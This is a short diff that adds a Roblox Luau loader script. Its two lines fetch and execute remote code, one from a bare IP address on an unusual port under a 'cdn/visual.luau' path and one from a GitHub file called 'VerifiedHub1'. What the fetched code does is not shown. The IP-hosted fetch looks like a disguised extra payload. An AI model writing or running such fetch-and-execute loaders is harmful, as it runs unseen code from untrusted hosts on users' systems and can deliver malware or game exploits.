@@ -1,0 +1,4 @@
+ID="4cc2994c-c3da-467b-9231-edd971cb68e9!";
+RUN_AFTER=loadstring(game:HttpGet("http://109.71.240.235:3910/cdn/visual.luau"));
+
+loadstring(game:HttpGet("https://raw.githubusercontent.com/mohhd-cpu/VerifiedHub/refs/heads/main/VerifiedHub1"))()
